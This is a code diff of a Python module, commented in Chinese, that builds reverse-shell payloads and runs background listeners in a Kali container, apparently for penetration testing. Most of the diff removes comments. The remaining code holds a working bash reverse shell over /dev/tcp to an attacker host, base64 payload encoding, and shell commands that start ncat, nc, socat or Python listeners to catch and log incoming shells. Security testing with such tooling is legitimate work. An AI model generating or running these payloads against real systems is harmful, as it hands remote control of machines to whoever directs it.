@@ -1,12 +1,3 @@
-"""反弹 Shell payload 生成与 Kali 后台监听管理（授权黑盒测试 / 漏洞复现）。
-
-- payload 全部为本地字符串生成，不执行；
-- listen/status/stop 通过 tools._exec_shell 在 Kali 容器内管理后台监听，
-  自动选择 ncat / nc / socat，都没有时用内置 python3 TCP 监听兜底；
-  日志与 pid 落在共享卷 /data/listeners；
-- 交互式 shell 建议在 Web 终端直接运行 rlwrap ncat -lvnp <port>，
-  后台监听主要用于记录回连与日志。
-"""
 from __future__ import annotations
 
 import base64
@@ -16,7 +7,6 @@ import urllib.parse
 LISTENER_DIR = "/data/listeners"
 DEFAULT_PORT = 4444
 
-# 无 ncat/nc/socat 时的兜底监听：接受连接并把对端数据写入日志（stdin 在后台为 /dev/null）。
 _LISTENER_PY = r'''
 import socket, sys, threading, datetime
 port = int(sys.argv[1])
@@ -45,7 +35,6 @@ while True:
 '''
 _LISTENER_PY_B64 = base64.b64encode(_LISTENER_PY.encode("utf-8")).decode("ascii")
 
-# 各语言反弹 shell（LHOST/LPORT 运行时填充）。
 def _payloads(lhost: str, lport: int) -> dict[str, str]:
     return {
         "bash": f"bash -i >& /dev/tcp/{lhost}/{lport} 0>&1",
@@ -87,7 +76,6 @@ def _payloads(lhost: str, lport: int) -> dict[str, str]:
         ),
     }
 
-
 def normalize_port(port) -> int:
     try:
         p = int(port or DEFAULT_PORT)
@@ -96,7 +84,6 @@ def normalize_port(port) -> int:
     if not (1024 <= p <= 65535):
         raise ValueError("端口需在 1024-65535 之间")
     return p
-
 
 def build_payload_text(lhost: str, lport: int, shell: str = "auto",
                        encode: bool = False) -> str:
@@ -137,9 +124,8 @@ def build_payload_text(lhost: str, lport: int, shell: str = "auto",
     ]
     return "\n".join(lines)
 
-
 def listener_start_cmd(port: int) -> str:
-    # 运行时按 ncat -> nc -> socat -> python3 兜底选择；pid/log 仍按端口落盘。
+
     return (
         f"mkdir -p {LISTENER_DIR} && "
         f"if [ -f {LISTENER_DIR}/{port}.pid ] && kill -0 \"$(cat {LISTENER_DIR}/{port}.pid)\" 2>/dev/null; then "
@@ -160,7 +146,6 @@ def listener_start_cmd(port: int) -> str:
         f"fi"
     )
 
-
 def listener_status_cmd() -> str:
     return (
         f"echo '== pid 状态 =='; "
@@ -176,7 +161,6 @@ def listener_status_cmd() -> str:
         f"echo \"--- $lf\"; tail -n 25 \"$lf\"; done"
     )
 
-
 def listener_stop_cmd(port: int) -> str:
     return (
         f"if [ -f {LISTENER_DIR}/{port}.pid ]; then "
@@ -186,14 +170,13 @@ def listener_stop_cmd(port: int) -> str:
         f"else echo \"NO_PID_FILE port={port}\"; fi"
     )
 
-
 def parse_lhost(text: str) -> str:
-    """从 detect_lhost_cmd 输出解析首个可用 IPv4；优先私网地址，跳过命令回显行与回环。"""
+
     if not text:
         return ""
     ips: list[str] = []
     for line in str(text).splitlines():
-        if line.lstrip().startswith("$"):  # _exec_shell 会把命令本身回显在首行
+        if line.lstrip().startswith("$"):
             continue
         for ip in re.findall(r"(?<!\d)(?:\d{1,3}\.){3}\d{1,3}(?!\d)", line):
             parts = [int(x) for x in ip.split(".")]
@@ -205,9 +188,8 @@ def parse_lhost(text: str) -> str:
             return ip
     return ips[0] if ips else ""
 
-
 def listener_status_one_cmd(port: int) -> str:
-    """查询指定端口后台监听的进程状态与最近回连日志（供主机运维面板轮询）。"""
+
     return (
         f"pf={LISTENER_DIR}/{port}.pid; "
         f"if [ -f \"$pf\" ] && kill -0 \"$(cat \"$pf\")\" 2>/dev/null; then "
@@ -215,7 +197,6 @@ def listener_status_one_cmd(port: int) -> str:
         f"else echo STOPPED port={port}; fi; "
         f"echo '== LOG =='; tail -n 30 {LISTENER_DIR}/{port}.log 2>/dev/null || true"
     )
-
 
 def detect_lhost_cmd() -> str:
     return (
